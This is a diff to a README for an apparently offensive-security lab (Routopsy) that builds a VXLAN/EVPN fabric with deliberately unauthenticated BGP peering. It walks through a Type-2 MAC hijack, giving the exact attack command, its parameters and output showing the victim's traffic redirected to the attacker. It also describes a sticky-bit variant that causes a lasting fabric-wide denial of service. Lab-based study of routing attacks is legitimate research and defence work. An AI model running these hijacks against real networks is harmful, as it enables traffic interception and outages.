@@ -34,6 +34,13 @@ lab) stands up the clean fabric and proves the control plane works**; the
   `address-family l2vpn evpn`; the spine is a `route-reflector-client` RR and has
   **no VTEP**. Each leaf runs `advertise-all-vni`, so `zebra` originates Type-3
   (per-VTEP IMET) and Type-2 (per-MAC) routes from the kernel VXLAN/bridge state.
+- **Permissive peering (the attack premise):** the spine accepts a **dynamic**
+  iBGP EVPN peer from the rogue-vantage subnet (`bgp listen range 172.31.0.8/30`),
+  unauthenticated, and reflects its routes like any client. This models the
+  unauthenticated-adjacency premise the rest of Routopsy relies on; it is what
+  lets the `attacker` node open the session below. A static route redistributed
+  into OSPF makes the rogue loopback `10.0.0.66` reachable so leaves can resolve
+  the next-hop the attacker advertises.
 - **Data plane:** `vxlan10100` (VNI 10100, `nolearning` — the control plane does
   the learning) bridged with the host access port in `br10` on each leaf.
 
@@ -80,11 +87,51 @@ prefixes under both `10.0.0.1:2` (local) and `10.0.0.2:2` (reflected from leaf2)
 ./destroy.sh
 ```
 
-## What the attack will do (later phases)
+## The attack: Type-2 MAC hijack
 
-The `attacker` node sits on the underlay with a reachable loopback (10.0.0.66). A
-rogue-VTEP hijack peers the spine RR's EVPN session from here and originates a
-**Type-2 route for host2's MAC** pointing at 10.0.0.66, so leaf1 (and every other
-VTEP) re-installs `host2 MAC → attacker` — pulling host2's traffic across the
-whole fabric. See the EVPN wiki page (published once the track lands) for the
-`routopsy` command and the defender-facing threat model.
+The `attacker` node sits on the underlay with a reachable loopback (10.0.0.66).
+`routopsy --evpn-hijack` peers the spine RR's EVPN session from here (the
+permissive `bgp listen range` accepts it) and originates a **Type-2 route for
+host2's MAC pointing at 10.0.0.66**, with the VNI's auto Route Target
+(`RT:65000:10100`), the VXLAN encapsulation community (`ET:8`) and a MAC-mobility
+sequence that out-ranks the genuine route. Every VTEP re-installs
+`host2 MAC → attacker`, so unicast for host2 is tunnelled to us from across the
+whole fabric — the control-plane analogue of the `vxlan/` data-plane FDB poison.
+
+First grab host2's MAC from the recon (or `show evpn mac`), then run the hijack
+from the attacker netns, pointing it at the spine's rogue-vantage address:
+
+```bash
+# host2's MAC (the victim):
+sudo docker exec clab-routopsyevpn-host2 cat /sys/class/net/eth1/address
+
+# From the attacker node's network namespace, hold the session 60s:
+sudo docker run --rm --net container:clab-routopsyevpn-attacker \
+  -v ~/rsrc/src:/opt/src -e PYTHONPATH=/opt/src --entrypoint routopsy \
+  routopsy:latest \
+  --evpn-hijack 172.31.0.9 --evpn-asn 65000 \
+  --evpn-local-ip 172.31.0.10 --evpn-router-id 10.0.0.66 \
+  --evpn-victim-mac <HOST2_MAC> --evpn-vtep 10.0.0.66 \
+  --evpn-vni 10100 --evpn-mobility-seq 10 --evpn-hold-time 60
+```
+
+While it holds the session, check leaf1 — the victim's MAC has moved to the
+attacker's VTEP:
+
+```bash
+sudo docker exec clab-routopsyevpn-leaf1 \
+  vtysh -c "show evpn mac vni 10100 mac <HOST2_MAC>"
+#   Remote VTEP: 10.0.0.66   <-- was 10.0.0.2 (leaf2); now the attacker
+#   Remote Seq: 10           <-- out-ranks the genuine seq 0
+```
+
+When the session drops (window elapses or Ctrl-C), Routopsy withdraws the route
+and the fabric cleanly reverts host2's MAC to the real leaf2 (`10.0.0.2`).
+
+`--evpn-sticky` sets the static/sticky bit instead: it pins the MAC harder but
+trips the fabric's duplicate-address detection and **freezes the victim MAC
+fabric-wide**, a noisier, longer-lasting DoS that does not cleanly revert. The
+default (above) is the surgical interception.
+
+See the EVPN wiki page (published once the track lands) for the defender-facing
+per-attack threat model.
